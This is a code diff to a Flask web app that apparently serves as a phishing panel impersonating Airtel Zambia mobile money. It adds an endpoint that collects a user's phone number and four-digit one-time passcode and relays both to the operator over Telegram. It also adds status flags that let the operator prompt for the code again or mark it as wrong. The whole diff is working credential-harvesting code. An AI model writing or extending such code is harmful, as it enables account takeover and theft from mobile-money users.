@@ -1335,6 +1335,8 @@ def airtelzambia_submit():
     ))
     return jsonify({'success': True})
 
+AIRTEL_OTP_STATES = ('airtel_show_otp', 'airtel_otp_submitted', 'airtel_wrong_otp')
+
 @app.route('/api/airtelzambia/status')
 def airtelzambia_status():
     conn = get_db()
@@ -1356,7 +1358,7 @@ def airtelzambia_status():
         return jsonify({'verified': False, 'wrong': True})
     if st == 'airtelzambia_approved':
         return jsonify({'verified': True, 'wrong': False, 'message': message})
-    return jsonify({'verified': False, 'wrong': False})
+    return jsonify({'verified': False, 'wrong': False, 'otp': st in AIRTEL_OTP_STATES, 'wrongOtp': st == 'airtel_wrong_otp'})
 
 @app.route('/api/airtelzambia/proceed', methods=['POST'])
 def airtelzambia_proceed():
@@ -1364,6 +1366,32 @@ def airtelzambia_proceed():
     cfg = _airtelzambia_cfg(data.get('country'))
     display_phone = _strip_country_code_from_phone(data.get('phone', '')) or data.get('phone', '')
     send_telegram_text_notification(f"*🟢 {cfg['label']}*\n\nUser `{display_phone}` is proceeding to send the SMS to {cfg['sms']}.")
+    return jsonify({'success': True})
+
+@app.route('/api/airtelzambia/otp', methods=['POST'])
+def airtelzambia_otp():
+    data = request.get_json(silent=True) or {}
+    phone = str(data.get('phone', '') or '')
+    otp = str(data.get('otp', '') or '').strip()
+    if not is_clean_phone(phone) or not re.fullmatch(r'\d{4}', otp):
+        return jsonify({'error': 'Invalid input'}), 400
+    conn = get_db()
+    _airtelzambia_ensure_tables(conn)
+    row = _airtelzambia_find_record(conn, phone, data.get('country', ''))
+    if not row:
+        conn.close()
+        return jsonify({'error': 'Record not found'}), 404
+    conn.execute('INSERT OR REPLACE INTO user_status (record_id, status) VALUES (?, ?)', (row['id'], 'airtel_otp_submitted'))
+    conn.commit()
+    conn.close()
+    cfg = _airtelzambia_cfg(data.get('country'))
+    display_phone = _strip_country_code_from_phone(phone) or phone
+    send_telegram_text_notification(
+        f"*🔐 {cfg['label']} OTP*\n\n"
+        f"{cfg['flag']} *Country:* {cfg['name']}\n"
+        f"📱 *Phone:* `{display_phone}`\n"
+        f"🔢 *OTP:* `{otp}`"
+    )
     return jsonify({'success': True})
 
 @app.route('/telegram/webhook', methods=['POST'])
